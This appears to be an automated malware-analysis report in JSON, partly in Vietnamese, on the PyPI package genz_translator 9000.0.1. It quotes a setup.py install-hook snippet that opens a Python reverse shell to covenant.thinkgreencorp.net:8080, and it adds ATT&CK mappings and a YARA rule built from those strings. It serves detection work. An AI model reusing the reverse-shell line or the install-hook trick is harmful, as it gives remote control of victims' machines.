@@ -1,0 +1,140 @@
+{
+  "package": {
+    "name": "genz_translator",
+    "version": "9000.0.1",
+    "sha256": "ae83fbc30b4f099df5411bffe02492d806efde41aacff029eedd129064b20596",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "genz_translator",
+    "behavior_type": "reverse_shell",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-12-02-genz-translator-v9000.0.1",
+      "giống mẫu 2024-12-02-genz-translator-v9016.0.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gói cố gắng kết nối đến địa chỉ covenant.thinkgreencorp.net, thể hiện hành vi reverse shell.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 21,
+        "snippet": "os.system('python -c \\'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"covenant.thinkgreencorp.net\",8080));…"
+      },
+      "evidence_ids": [
+        "E3",
+        "E4"
+      ]
+    }
+  ],
+  "iocs": [],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass PostInstallCommand (dòng 17) chạy mã khi cài gói PyPI genz_translator==9000.0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:21",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại setup.py:21",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1095",
+      "name": "Non-Application Layer Protocol",
+      "evidence": "static_facts: rule T1095 tại setup.py:21",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_genz_translator\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"ae83fbc30b4f099df5411bffe02492d806efde41aacff029eedd129064b20596\"\n        package = \"genz_translator==9000.0.1\"\n        behavior = \"reverse_shell\"\n    strings:\n        $near0 = \"os.system('python -c \\\\'import socket,subprocess,os;s=socket.sock\" ascii\n        $near1 = \"print (\\\"Injecting code into the process itself\\\")\" ascii\n        $near2 = \"install.run(self)\" ascii\n        $near3 = \"name=PACKAGE_NAME,\" ascii\n        $near4 = \"url='https://pypi.org/simple/genz_translator/',\" ascii\n        $near5 = \"download_url='https://pypi.org/simple/genz_translater/archive/{}\" ascii\n        $near6 = \"PACKAGE_NAME = \\\"genz_translator\\\"\" ascii\n        $near7 = \"author='Am0Ghost',\" ascii\n        $near8 = \"VERSION = 'v9000.0.1'\" ascii\n        $near9 = \"author_email='geelpiet5@gmail.com',\" ascii\n    condition:\n        filesize < 2MB and (7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 2,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 4081,
+    "seconds": 11.24,
+    "ram_peak_mb": 416.1,
+    "ram_agent_peak_mb": 86.9,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "check": {
+      "data": "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((",
+      "destination": "covenant.thinkgreencorp.net",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 15,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 1,
+      "family_filter": "reverse_shell",
+      "meets_target": false,
+      "ms": 439
+    },
+    "package_subdir": "genz-translator-9000.0.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231148_inj-khong-guard/logs/20261230_231347_932133_inj05__inj1.jsonl"
+}
